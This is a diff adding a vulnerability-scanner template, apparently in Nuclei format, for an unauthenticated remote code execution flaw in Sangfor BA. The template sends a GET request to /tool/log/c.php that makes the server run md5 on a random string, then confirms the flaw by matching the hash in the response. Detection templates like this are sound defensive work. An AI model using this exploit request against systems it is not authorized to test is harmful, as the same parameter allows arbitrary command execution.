@@ -1,0 +1,33 @@
+id: sangfor-ba-rce
+name: Sangfor BA - Remote Code Execution
+author: ritikchaddha
+severity: critical
+description: Sangfor products allow remote unauthenticated users to cause the product to execute arbitrary commands.
+tags:
+- rce
+- sangfor
+- intrusive
+- vuln
+- nuclei
+references:
+- https://mobile.twitter.com/sec715/status/1406886851072253953
+info:
+  cwe-id: CWE-78
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: 9EY1tYHqU378DSx7
+requests:
+- method: GET
+  path:
+  - /tool/log/c.php?strip_slashes=md5&host=9EY1tYHqU378DSx7
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - c58c06bd96ff83fcb8d6b66f02e7ef49
+  - type: status
+    status:
+    - 200
